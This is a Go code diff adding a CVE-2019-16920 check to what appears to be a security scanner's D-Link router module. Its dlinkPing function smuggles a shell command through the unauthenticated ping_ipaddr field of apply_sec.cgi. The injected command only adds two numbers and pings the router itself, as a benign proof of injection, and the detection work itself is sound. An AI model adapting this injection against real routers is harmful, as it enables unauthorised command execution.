@@ -3,6 +3,7 @@ package apps
 import (
 	"bytes"
 	"context"
+	"fmt"
 	"net"
 	"net/http"
 	"net/url"
@@ -26,6 +27,7 @@ const (
 	// CVE-2021-40655 and CVE-2024-0769.
 	ruleDLinkGetcfg = "app.dlink.cve-2021-40655"
 	ruleDLinkHedwig = "app.dlink.cve-2024-0769"
+	ruleDLinkPing   = "app.dlink.cve-2019-16920"
 	// dlinkUPnPPort is where these routers serve UPnP's SOAP and events.
 	dlinkUPnPPort = "49152"
 	hnapAction    = "http://purenetworks.com/HNAP1/GetDeviceSettings"
@@ -66,10 +68,15 @@ var dlinkPage = regexp.MustCompile(`(?i)<title>\s*D-Link|/HNAP1|support\.dlink\.
 //     far "../" climbs, and answers what it writes. The probe loads
 //     getcfg's clock settings, and a file that doesn't exist as a control.
 //
+//   - CVE-2019-16920 (DIR-652, DIR-655, DIR-866L, DHP-1565 and others, from
+//     another maker's code): apply_sec.cgi needs no sign-in, and its
+//     ping_test puts the address in a shell command: see dlinkPing.
+//
 // The UPnP port (49152) is asked on the target's host when the web
 // interface is the target; it's often reachable only from inside.
 // Validated on the DIR-645 1.04B12 and 1.05B01 (which fixes HNAP) and the
-// DIR-868L 1.12B04 in test/labs/firmware.
+// DIR-868L 1.12B04, and the last on the DIR-866L 1.03B04, in
+// test/labs/firmware.
 type DLinkRouter struct {
 	// UPnPPort is the UPnP server's port (default 49152).
 	UPnPPort string
@@ -78,14 +85,14 @@ type DLinkRouter struct {
 func (DLinkRouter) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.dlink-router",
-		Name: "D-Link router command injection and settings disclosure (CVE-2015-2051, CVE-2018-6530, CVE-2019-17621, CVE-2021-40655, CVE-2024-0769)",
+		Name: "D-Link router command injection and settings disclosure (CVE-2015-2051, CVE-2018-6530, CVE-2019-16920, CVE-2019-17621, CVE-2021-40655, CVE-2024-0769)",
 		Description: "On D-Link routers, puts a sleep in HNAP's SOAPAction header and in the service of the UPnP " +
-			"port's soap.cgi and gena.cgi, timed, and reads the clock's settings from getcfg.php and hedwig.cgi without " +
-			"signing in. Nothing but sleep runs, and no password is read.",
+			"port's soap.cgi and gena.cgi, timed, has the ping test compare a sum with right and wrong answers, and reads the clock's settings from getcfg.php and hedwig.cgi without " +
+			"signing in. No password is read.",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "dlink", "device", "cmdi", "rce", "disclosure"},
-		Rules:         []string{ruleDLinkHNAP, ruleDLinkSOAP, ruleDLinkGENA, ruleDLinkGetcfg, ruleDLinkHedwig},
+		Rules:         []string{ruleDLinkHNAP, ruleDLinkSOAP, ruleDLinkPing, ruleDLinkGENA, ruleDLinkGetcfg, ruleDLinkHedwig},
 	}
 }
 
@@ -99,6 +106,7 @@ func (c DLinkRouter) Run(ctx context.Context, env *engine.Env) error {
 		dlinkHNAP(ctx, env)
 		dlinkGetcfg(ctx, env)
 		dlinkHedwig(ctx, env)
+		dlinkPing(ctx, env)
 	}
 	if !dlink {
 		return nil
@@ -274,4 +282,42 @@ func dlinkHedwig(ctx context.Context, env *engine.Env) {
 		"a file that doesn't exist answered none. DEVICE.ACCOUNT, which holds the administrator's password, wasn't asked for"}
 	env.Emit(finding.Finding{RuleID: ruleDLinkHedwig, Confidence: finding.ConfidenceCertain,
 		Location: finding.Location{URL: ex.Request.URL.String(), Method: http.MethodPost, Parameter: "service", ParameterIn: "body"}, Evidence: ev})
+}
+
+// dlinkPing has the ping test's shell compare a sum with the right answer
+// and with a wrong one, twice, and ping the router itself when they match.
+// The router's own ping is silenced, so the page's "is alive" is the second
+// one's. (The page waits for six seconds at most, looking once a second,
+// which leaves a timed probe too little.)
+func dlinkPing(ctx context.Context, env *engine.Env) {
+	page := env.Target.ResolveReference(&url.URL{Path: "/apply_sec.cgi"}).String()
+	try := func(right bool) (string, *httpx.Exchange) {
+		// Longer, and the router's buffer cuts it.
+		x, y := inject.Number(10000, 49999), inject.Number(10000, 49999)
+		sum := x + y
+		if !right {
+			sum += inject.Number(1, 9)
+		}
+		address := fmt.Sprintf("127.0.0.1 >/dev/null\n[ $((%d+%d)) = %d ]&&ping -c 1 127.0.0.1", x, y, sum)
+		return address, dlinkPost(ctx, env, "/apply_sec.cgi", "application/x-www-form-urlencoded", url.Values{
+			"html_response_page": {"tools_vct.asp"}, "action": {"ping_test"}, "ping_ipaddr": {address}}.Encode())
+	}
+	const alive, silent = "127.0.0.1 is alive", "No response from host"
+	var payload string
+	var shown *httpx.Exchange
+	for _, right := range []bool{true, false, true, false} {
+		address, ex := try(right)
+		if ex == nil || bytes.Contains(ex.Body, []byte(alive)) != right || bytes.Contains(ex.Body, []byte(silent)) == right {
+			return
+		}
+		if right {
+			payload, shown = address, ex
+		}
+	}
+	ev := shown.Evidence()
+	ev.Payload, ev.Highlight = payload, alive
+	ev.Data = map[string]string{"shown": "the ping test answered \"is alive\" when the sum in its address was right, and \"No response from host\" " +
+		"when it was wrong, twice each: a shell added the numbers. The router pinged only itself"}
+	env.Emit(finding.Finding{RuleID: ruleDLinkPing, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: page, Method: http.MethodPost, Parameter: "ping_ipaddr", ParameterIn: "body"}, Evidence: ev})
 }
